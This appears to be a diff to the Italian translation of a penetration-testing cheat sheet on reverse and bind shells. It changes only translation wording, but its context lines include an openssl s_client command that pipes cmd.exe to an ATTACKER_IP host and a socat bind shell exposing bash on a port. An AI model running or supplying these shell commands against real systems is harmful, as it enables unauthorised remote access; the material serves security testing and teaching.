@@ -6,7 +6,7 @@ Se hai domande su una di queste shell, puoi verificarle con [explainshell](https
 
 ## <span class="translation-source-anchor" id="full-tty"></span>TTY completo
 
-**Una volta ottenuta una shell inversa**[ **leggi questa pagina per ottenere un TTY completo**](full-ttys.md).
+**Una volta ottenuta una shell inversa**[ **leggi questa pagina per ottenere una TTY completa**](full-ttys.md).
 
 Anche i payload di base per le shell inverse raccolti di seguito sono documentati nei cheat sheet di HighOn.Coffee e PayloadsAllTheThings; prima di sceglierne uno, verifica che l'interprete e le utilità siano disponibili sul sistema bersaglio.<sup>[[1]](#references)[[4]](#references)</sup>
 
@@ -391,7 +391,7 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### <span class="translation-source-anchor" id="bind-shell"></span>Shell in ascolto
+### <span class="translation-source-anchor" id="bind-shell"></span>Shell bind
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
